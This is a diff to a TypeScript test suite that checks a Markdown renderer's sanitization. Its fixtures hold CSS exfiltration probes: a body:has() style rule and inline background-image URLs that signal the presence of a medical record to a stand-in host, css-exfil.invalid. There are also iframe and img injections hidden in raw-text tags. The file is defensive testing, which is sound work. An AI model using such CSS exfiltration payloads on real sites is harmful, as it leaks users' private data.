@@ -33,6 +33,9 @@ export async function validateMarkdownSanitization(): Promise<{ checks: number; 
   const fixtures = document.createElement('main');
   document.body.append(fixtures);
   const failures: string[] = [];
+  // Application icons have inline animation styles. Authored data-* attributes
+  // are stripped, so Markdown cannot grant itself this exception.
+  const authoredCss = 'style, [style]:not(svg.entity-icon[data-icon] *)';
   let checks = 0;
   const check = (name: string, actual: unknown) => { checks++; if (!actual) failures.push(name); };
   const privateRecord = document.createElement('a');
@@ -44,13 +47,13 @@ export async function validateMarkdownSanitization(): Promise<{ checks: number; 
         + '<style>body:has(a[data-ref-id*="medical"]) { background-image: url("https://css-exfil.invalid/medical-present"); }</style>\n\n'
         + '<div style="background-image:url(https://css-exfil.invalid/inline)"><strong>Keep this content.</strong></div>');
       fixtures.append(root);
-      check(`${name} removes CSS metadata probes and inline styles`, !root.querySelector('style, [style]'));
+      check(`${name} removes CSS metadata probes and inline styles`, !root.querySelector(authoredCss));
       check(`${name} removes CSS network destinations`, !root.innerHTML.includes('css-exfil.invalid'));
       check(`${name} preserves harmless content and formatting`, root.textContent?.includes('Shared note.')
         && root.querySelector('strong')?.textContent === 'Keep this content.');
 
-      const handle = '#location/?geo=51.5034,-0.1276&postal=10%20Downing%20Street/London/GB/';
-      const unresolved = '#location/?postal=10%20Downing%20Street/London/GB/';
+      const handle = 'aside:/location/?geo=51.5034,-0.1276&postal=10%20Downing%20Street/London/GB/';
+      const unresolved = 'aside:/location/?postal=10%20Downing%20Street/London/GB/';
       const location = render(`Visit ${handle}. [**Office**](${handle}). [Home](${unresolved}).\n\n`
         + `<span data-location-handle="${handle}" data-location-markdown-label="Forged">ordinary</span>`);
       fixtures.append(location);
@@ -65,6 +68,10 @@ export async function validateMarkdownSanitization(): Promise<{ checks: number; 
     }
     check('private record metadata remains intact', privateRecord.dataset.refId === '2026-08-22-medical-appointment');
     check('CSS probes cannot apply to the application', !getComputedStyle(document.body).backgroundImage.includes('css-exfil.invalid'));
+
+    const rawText = renderEntryDetail(entry('Literal <textarea><iframe src="https://example.invalid/"></iframe></textarea>.\n\n'
+      + '<div><title><img src="https://example.invalid/"></title></div>'), opts);
+    check('raw-text contents never turn into active media or frames', !rawText.querySelector('img, iframe'));
 
     const linkExamples = entry('See [Issue](issue-tracker://tickets/123), <a href="WEB+DEMO.app:sample">HTML link</a>, '
       + '[Look-alike](web+demoxapp:sample), <a href="other2-app:sample">Unlisted</a>, '
@@ -87,9 +94,9 @@ export async function validateMarkdownSanitization(): Promise<{ checks: number; 
     const svg = renderEntryDetail(entry('Safe example.\n\n'
       + '<svg xmlns="http://www.w3.org/2000/svg"><style>body { background:url(https://css-exfil.invalid/svg); }</style>'
       + '<text style="fill:red">Caption</text></svg>\n\n'
-      + `**Important** [reference](#project/${id}).`), opts);
+      + `**Important** [reference](aside:/project/${id}).`), opts);
     fixtures.append(svg);
-    check('authored SVG cannot carry CSS', !svg.querySelector('style, [style]') && !svg.innerHTML.includes('css-exfil.invalid'));
+    check('authored SVG cannot carry CSS', !svg.querySelector(authoredCss) && !svg.innerHTML.includes('css-exfil.invalid'));
     check('safe SVG content survives', svg.querySelector('svg text')?.textContent === 'Caption');
     check('safe Markdown formatting survives', svg.querySelector('strong')?.textContent === 'Important');
     const reference = svg.querySelector(`a[data-ref-id="${id}"]`);
@@ -100,7 +107,7 @@ export async function validateMarkdownSanitization(): Promise<{ checks: number; 
     const diagram = 'flowchart LR\n  A[Start] --> B[Finish]';
     const source = renderEntryDetail(entry(`Source examples.\n\n\`${css}\`\n\n\`\`\`html\n${css}\n\`\`\`\n\n\`\`\`mermaid\n${diagram}\n\`\`\``), opts);
     fixtures.append(source);
-    check('literal CSS examples remain inert', !source.querySelector('style, [style]'));
+    check('literal CSS examples remain inert', !source.querySelector(authoredCss));
     check('literal CSS examples retain their contents', [...source.querySelectorAll('code')].map(code => code.textContent).join('|')
       === [css, `${css}\n`, `${diagram}\n`].join('|'));
     check('Mermaid source is still prepared', source.querySelector('.mermaid-diagram code.language-mermaid')?.textContent === `${diagram}\n`);
